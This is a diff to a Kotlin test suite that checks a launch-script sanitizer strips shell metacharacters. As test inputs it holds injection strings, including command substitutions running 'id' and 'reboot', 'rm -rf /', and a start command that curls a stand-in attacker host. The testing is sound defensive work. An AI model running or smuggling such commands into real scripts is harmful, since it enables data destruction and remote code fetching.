@@ -66,28 +66,28 @@ class LaunchScriptEscapingTest {
 
     @Test
     fun sanitizeScriptTokenDropsEveryShellMetacharacter() {
-        assertEquals("OpenVM", sanitizeScriptToken("OpenVM"))
-        assertEquals("openvm-2", sanitizeScriptToken("openvm-2"))
-        assertEquals("a.b_c", sanitizeScriptToken("a.b_c"))
+        assertEquals("OpenVM", sanitizeScriptToken("OpenVM", fallback = "fb"))
+        assertEquals("openvm-2", sanitizeScriptToken("openvm-2", fallback = "fb"))
+        assertEquals("a.b_c", sanitizeScriptToken("a.b_c", fallback = "fb"))
         // Quotes, dollars, backticks, pipes, semicolons, redirections… all gone;
         // only the inert letters survive.
-        assertEquals("uidxreboot", sanitizeScriptToken("u`\$(id)`x\"\$(reboot)\""))
-        assertEquals("xrm-rf", sanitizeScriptToken("x'; rm -rf /"))
-        assertEquals("xyz", sanitizeScriptToken("x|y&z"))
-        assertEquals("ab", sanitizeScriptToken("a\nb"))
-        assertEquals("a-b", sanitizeScriptToken("a - b"))
+        assertEquals("uidxreboot", sanitizeScriptToken("u`\$(id)`x\"\$(reboot)\"", fallback = "fb"))
+        assertEquals("xrm-rf", sanitizeScriptToken("x'; rm -rf /", fallback = "fb"))
+        assertEquals("xyz", sanitizeScriptToken("x|y&z", fallback = "fb"))
+        assertEquals("ab", sanitizeScriptToken("a\nb", fallback = "fb"))
+        assertEquals("a-b", sanitizeScriptToken("a - b", fallback = "fb"))
     }
 
     @Test
     fun sanitizeScriptTokenHonorsExtraCharsAndFallback() {
         // Paths keep their slashes, multi-word commands keep spaces.
-        assertEquals("/usr/bin/sway", sanitizeScriptToken("/usr/bin/sway", extra = "/ "))
+        assertEquals("/usr/bin/sway", sanitizeScriptToken("/usr/bin/sway", extra = "/ ", fallback = "fb"))
         assertEquals(
             "startxfce4 --wayland",
-            sanitizeScriptToken("startxfce4 --wayland", extra = "/ ")
+            sanitizeScriptToken("startxfce4 --wayland", extra = "/ ", fallback = "fb")
         )
         // Spaces are NOT kept without the explicit opt-in.
-        assertEquals("JohnDoe", sanitizeScriptToken("John Doe"))
+        assertEquals("JohnDoe", sanitizeScriptToken("John Doe", fallback = "fb"))
         // Nothing safe left → caller's fallback.
         assertEquals("OpenVM", sanitizeScriptToken("\"'`\$;", fallback = "OpenVM"))
         assertEquals("openbox", sanitizeScriptToken("", fallback = "openbox"))
@@ -160,7 +160,7 @@ class LaunchScriptEscapingTest {
         // Pre-fix, `exec dbus-run-session -- $startCmd` with a `;` in the
         // baked command ran the payload as its own command.
         val script = scriptFor(
-            startCmd = "mate-session;\$(curl evil.example)|\`id\`"
+            startCmd = "mate-session;\$(curl evil.example)|`id`"
         )
         assertShellParses(script, "evil-startcmd")
         assertFalse(script.contains("mate-session;\$(curl"))
